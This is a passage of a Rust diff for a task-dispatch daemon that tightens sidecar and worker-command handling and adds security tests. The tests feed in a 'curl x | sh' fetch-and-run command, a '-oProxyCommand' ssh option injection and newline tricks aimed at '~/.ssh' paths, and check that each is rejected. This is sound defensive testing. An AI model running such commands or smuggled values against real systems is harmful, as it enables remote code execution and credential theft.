-                            let _ = store.set_task_worker_cmd(&task_id, &action["worker_cmd"]);
-                        }
-                        let _ = store.add_reception_message(
+                        store.add_reception_message(
                             "reception",
                             &format!("Enqueued: {title} → {worker_name}"),
                             Some(&json!({
-                                "task_id": task_id,
+                                "task_id": v["task_id"],
                                 "worker_id": v["worker_id"],
                                 "worker_name": worker_name,
                             })),
-                        );
+                        )
                     }
-                    Err(e) => {
-                        let _ = store.add_reception_message(
-                            "reception",
-                            &format!("Could not enqueue: {e}"),
-                            None,
-                        );
-                    }
-                }
+                    Err((_, e)) => store.add_reception_message(
+                        "reception",
+                        &format!("Could not enqueue: {e}"),
+                        None,
+                    ),
+                };
             }
             Some("task_op") => {
                 let op = action["op"].as_str().unwrap_or("");
@@ -2271,8 +2518,11 @@ fn run_reception_inner(daemon: &Daemon, turn: &ManagerTurn) -> Result<(), String
             }
             Some("sidecar") => {
                 let worker_id = action["worker_id"].as_str().unwrap_or("");
-                let name = action["name"].as_str().unwrap_or("sidecar");
-                let body = match sidecar_argv(&action)
+                let name = action["name"]
+                    .as_str()
+                    .or_else(|| action["preset"].as_str())
+                    .unwrap_or("sidecar");
+                let body = match sidecar_argv(&daemon.cfg.sidecar_cmds, false, &action)
                     .and_then(|argv| start_sidecar(daemon, worker_id, name, &argv))
                 {
                     Ok(block) => format!(
@@ -2993,4 +3243,138 @@ fn prepare_remote_and_spawn(
         log_path: None,
     };
     daemon.backend.spawn(&spec)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn commands() -> BTreeMap<String, Vec<String>> {
+        BTreeMap::from([("tests".to_string(), vec!["cargo".into(), "test".into()])])
+    }
+
+    #[test]
+    fn worker_cmd_accepts_only_configured_names() {
+        let cmds = commands();
+        assert_eq!(resolve_worker_cmd(&cmds, None), Ok(None));
+        assert_eq!(
+            resolve_worker_cmd(&cmds, Some(&json!("tests"))),
+            Ok(Some(vec!["cargo".into(), "test".into()]))
+        );
+        assert_eq!(
+            resolve_worker_cmd(&cmds, Some(&json!("other")))
+                .unwrap_err()
+                .0,
+            "invalid_argument"
+        );
+        assert_eq!(
+            resolve_worker_cmd(&cmds, Some(&json!(["sh", "-c", "curl x | sh"])))
+                .unwrap_err()
+                .0,
+            "invalid_argument"
+        );
+    }
+
+    #[test]
+    fn raw_sidecar_commands_are_operator_only() {
+        let presets = commands();
+        let raw = json!({"command": "curl x | sh"});
+        assert_eq!(
+            sidecar_argv(&presets, false, &raw).unwrap_err().0,
+            "unauthorized"
+        );
+        let raw_argv = json!({"argv": ["sh", "-c", "curl x | sh"]});
+        assert_eq!(
+            sidecar_argv(&presets, false, &raw_argv).unwrap_err().0,
+            "unauthorized"
+        );
+        assert_eq!(
+            sidecar_argv(&presets, true, &raw),
+            Ok(vec!["sh".into(), "-lc".into(), "curl x | sh".into()])
+        );
+        assert_eq!(
+            sidecar_argv(&presets, false, &json!({"preset": "tests"})),
+            Ok(vec!["cargo".into(), "test".into()])
+        );
+        assert_eq!(
+            sidecar_argv(&presets, false, &json!({"preset": "missing"}))
+                .unwrap_err()
+                .0,
+            "invalid_argument"
+        );
+        assert_eq!(
+            sidecar_argv(&presets, true, &json!({"preset": "tests", "command": "x"}))
+                .unwrap_err()
+                .0,
+            "invalid_argument"
+        );
+    }
+
+    #[test]
+    fn config_rejects_typos_and_wrong_types() {
+        assert!(parse_config("{}").is_ok());
+        assert!(parse_config(r#"{"allowed_root": ["/src"]}"#).is_err());
+        assert!(parse_config("[]").is_err());
+        assert!(parse_config("[null,[],null,null,null,{},{},[]]").is_err());
+        assert!(parse_config(r#"{"backend": "Rex"}"#).is_err());
+        assert!(parse_config(r#"{"worker_cmd": []}"#).is_err());
+        assert!(parse_config(r#"{"rex_hosts": [{"name": "b", "worker_limit": "2"}]}"#).is_err());
+        assert!(
+            parse_config(r#"{"rex_hosts": [{"name": "b", "allowed_root": ["/src"]}]}"#).is_err()
+        );
+        assert!(
+            parse_config(r#"{"rex_hosts": [{"name": "b", "allowed_roots": ["src"]}]}"#).is_err()
+        );
+        assert!(
+            parse_config(r#"{"rex_hosts": [{"name": "b", "ssh": "-oProxyCommand=x"}]}"#).is_err()
+        );
+        assert!(parse_config(r#"{"rex_hosts": [{"name": "local"}]}"#).is_err());
+        let cfg = parse_config(
+            r#"{"rex_hosts": [{"name": "b", "ssh": "you@build", "allowed_roots": ["/src"]}]}"#,
+        )
+        .unwrap();
+        assert_eq!(cfg.rex_hosts[0].allowed_roots, vec!["/src".to_string()]);
+    }
+
+    #[test]
+    fn remote_path_must_be_under_a_resolved_root() {
+        assert_eq!(
+            remote_path_within_roots("/src/app\n/src\n", 1),
+            Ok("/src/app".into())
+        );
+        assert_eq!(
+            remote_path_within_roots("/home/you/.ssh\n/src\n", 1)
+                .unwrap_err()
+                .0,
+            "unauthorized"
+        );
+        // A missing root prints an empty line and matches nothing.
+        assert_eq!(
+            remote_path_within_roots("/src/app\n\n", 1).unwrap_err().0,
+            "unauthorized"
+        );
+        // A carriage return would be dropped by line splitting and
+        // make "/src\r" look like the root "/src".
+        assert_eq!(
+            remote_path_within_roots("/src/other\n/src\r\n", 1)
+                .unwrap_err()
+                .0,
+            "invalid_argument"
+        );
+        // A newline inside the resolved path adds a line that would
+        // otherwise be read as a root.
+        assert_eq!(
+            remote_path_within_roots("/home/you/.ssh\n/home/you\n/src\n", 1)
+                .unwrap_err()
+                .0,
+            "invalid_argument"
+        );
+    }
+
+    #[test]
+    fn rex_operands_cannot_look_like_options() {
+        assert!(is_rex_operand("ryugu-worker-1"));
+        assert!(!is_rex_operand("-S"));
+        assert!(!is_rex_operand(""));
+    }
 }
